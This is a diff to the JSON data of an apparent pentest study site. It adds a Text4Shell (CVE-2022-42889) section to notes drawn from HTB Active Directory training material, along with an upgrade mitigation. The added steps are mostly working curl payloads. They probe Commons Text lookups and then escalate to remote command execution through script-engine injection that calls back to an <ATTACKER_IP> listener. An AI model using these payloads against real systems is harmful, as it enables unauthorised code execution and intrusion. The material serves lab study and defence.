@@ -1107,6 +1107,90 @@
    "tables": []
   },
   {
+   "id": "bleeding-edge-4a-text4shell-commons-text-interpolation-cve-2022-42889",
+   "title": "4a. Text4Shell — Commons Text interpolation (CVE-2022-42889)",
+   "rawTitle": "4a. Text4Shell — Commons Text interpolation (CVE-2022-42889)",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "A second string-lookup bug, this time in Apache Commons Text 1.5–1.9. Any application that passes user input to `StringSubstitutor` with the default interpolator evaluates `${script:}`, `${dns:}` and `${url:}` prefixes. It is the same shape as Log4Shell, with a different class and a smaller set of affected libraries — worth a probe whenever a Java service echoes your input back."
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-24",
+     "n": "24",
+     "title": "Probe for Commons Text lookups",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" --get --data-urlencode 'q=${script:javascript:3*3}'\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" -H 'X-Api-Version: ${script:javascript:3*3}'\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" --get --data-urlencode 'q=${url:utf-8:http://<ATTACKER_IP>:<LOCAL_PORT>/t4s}'"
+      },
+      {
+       "lang": "bash",
+       "code": "# listener for the blind variant\npython3 -m http.server <LOCAL_PORT>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`9` where the literal expression should have been echoed, or a GET for `/t4s` in the listener log.",
+      "decision": "`9` or a callback → the interpolator is active; go to Step 25. Literal text only → not Commons Text, or the interpolator is disabled (`StringSubstitutor.createInterpolator()` is the vulnerable factory). A stack trace naming `commons-text` → record the version and confirm it is in the 1.5–1.9 range.",
+      "next": "Step 25.",
+      "mistake": "testing only query parameters. Headers, JSON bodies, filenames and template fields are all sinks if the application feeds them to the substitutor.",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "**Purpose:** distinguish a real lookup from a reflected string. The arithmetic result and the callback both prove evaluation; the literal `${...}` proves only reflection.",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bleeding-edge-25",
+     "n": "25",
+     "title": "Escalate to command execution",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" --get \\\n  --data-urlencode 'q=${script:javascript:java.lang.Runtime.getRuntime().exec(\"curl http://<ATTACKER_IP>:<LOCAL_PORT>/rce\")}'"
+      },
+      {
+       "lang": "bash",
+       "code": "# when JavaScript is unavailable in the JVM, request a class through the script engine\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" --get \\\n  --data-urlencode 'q=${script:javascript:new java.lang.ProcessBuilder(\"id\").start()}'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a GET for `/rce` in the listener log, or a process start visible in the application log. The response body usually stays unchanged.",
+      "decision": "callback arrives → RCE confirmed; capture the JVM version and the `commons-text` version for the report. No callback → the engine may run with a security manager or a stripped script engine; fall back to `${url:}` or `${dns:}` exfiltration of data you can already read.",
+      "next": "stop, clean up the listener, and document. The affected versions and mitigation belong in the report.",
+      "mistake": "expecting the command output in the HTTP response. `exec` returns nothing to the substitutor; use a callback or write to a file you can read through the app.",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "**Purpose:** turn the lookup into a process start and prove it out of band, because the command's stdout is not returned through the substitutor.",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
    "id": "bleeding-edge-mitigations",
    "title": "Mitigations",
    "rawTitle": "5. Mitigations",
@@ -1118,7 +1202,8 @@
       "Enable Extended Protection for Authentication **and** Require SSL, so Certificate Authority Web Enrollment and Certificate Enrollment Web Service only accept HTTPS.",
       "Disable NTLM authentication on Domain Controllers.",
       "Disable NTLM on AD CS servers via Group Policy.",
-      "Disable NTLM for IIS on AD CS servers running Web Enrollment and Certificate Enrollment Web Service."
+      "Disable NTLM for IIS on AD CS servers running Web Enrollment and Certificate Enrollment Web Service.",
+      "Upgrade Apache Commons Text to 1.10 or later, and never build the default `StringSubstitutor` interpolator from untrusted input."
      ]
     },
     {
@@ -1153,12 +1238,12 @@
    "blocks": [
     {
      "type": "p",
-     "text": "Commands, flags and argument order are reproduced from the HTB *Active Directory Enumeration & Attacks* section “Bleeding Edge Vulnerabilities”. Target-specific values (IP addresses, domain, credentials, hashes, certificate bodies) were replaced with this site's variables; the source's literal values remain visible in the output excerpts. Outputs are labelled **source excerpt** and were not produced on this machine. `impacket-smbserver`, `impacket-ntlmrelayx` and `impacket-rpcdump` exist here and the `secretsdump`/`rpcdump` flag spellings were checked, but no domain was attacked, no payload was executed and no ticket was requested for this page."
+     "text": "Commands, flags and argument order are reproduced from the HTB *Active Directory Enumeration & Attacks* section “Bleeding Edge Vulnerabilities”. Target-specific values (IP addresses, domain, credentials, hashes, certificate bodies) were replaced with this site's variables; the source's literal values remain visible in the output excerpts. Outputs are labelled **source excerpt** and were not produced on this machine. `impacket-smbserver`, `impacket-ntlmrelayx` and `impacket-rpcdump` exist here and the `secretsdump`/`rpcdump` flag spellings were checked, but no domain was attacked, no payload was executed and no ticket was requested for this page. The Text4Shell steps (24–25) were written from the CVE-2022-42889 advisory and the Commons Text lookup documentation; nothing was sent to a Java service, so they remain **Conditional** and **Documented**."
     }
    ],
    "tables": []
   }
  ],
- "stepCount": 23,
- "commandCount": 31
+ "stepCount": 25,
+ "commandCount": 35
 }
